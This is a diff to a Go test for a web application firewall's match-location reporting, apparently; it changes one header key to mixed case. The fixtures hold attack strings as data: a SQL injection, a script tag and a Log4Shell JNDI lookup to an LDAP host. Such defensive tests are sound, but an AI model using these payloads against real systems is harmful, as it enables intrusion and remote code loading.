@@ -33,7 +33,7 @@ func TestMatchLocation(t *testing.T) {
 	}{
 		"arg":                 {fakeMatchData{variables.Args, "q", "1' OR 1=1--"}, "ARGS:q"},
 		"json arg":            {fakeMatchData{variables.ArgsPost, "json.user.name", "<script>"}, "ARGS_POST:json.user.name"},
-		"header":              {fakeMatchData{variables.RequestHeaders, "x-api-version", "${jndi:ldap://x/a}"}, "REQUEST_HEADERS:x-api-version"},
+		"header":              {fakeMatchData{variables.RequestHeaders, "X-Api-Version", "${jndi:ldap://x/a}"}, "REQUEST_HEADERS:x-api-version"},
 		"body, no key":        {fakeMatchData{variables.RequestBody, "", "${jndi:ldap://x/a}"}, "REQUEST_BODY"},
 		"uri":                 {fakeMatchData{variables.RequestURI, "", "/?q=x"}, "REQUEST_URI"},
 		"names: key is value": {fakeMatchData{variables.ArgsNames, "${jndi:ldap://x/a}", "${jndi:ldap://x/a}"}, "ARGS_NAMES"},
